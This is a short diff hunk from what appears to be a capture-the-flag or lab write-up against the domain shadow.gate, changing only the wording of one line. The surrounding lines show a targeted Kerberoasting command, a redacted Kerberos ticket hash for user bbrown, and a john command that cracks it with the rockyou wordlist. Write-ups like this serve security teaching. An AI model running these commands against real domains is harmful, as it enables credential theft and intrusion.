@@ -984,7 +984,7 @@ python3 targetedKerberoast.py -d shadow.gate -u jtrueblood -p <REDACTED> --reque
 bbrown:$krb5tgs$23$*bbrown$SHADOW.GATE$shadow.gate/bbrown*$<REDACTED>
 ```
 
-* We crack it `john`
+* We crack it using `john`
 
 ```
 john bbrown_krb.hash -w=/usr/share/wordlists/rockyou.txt
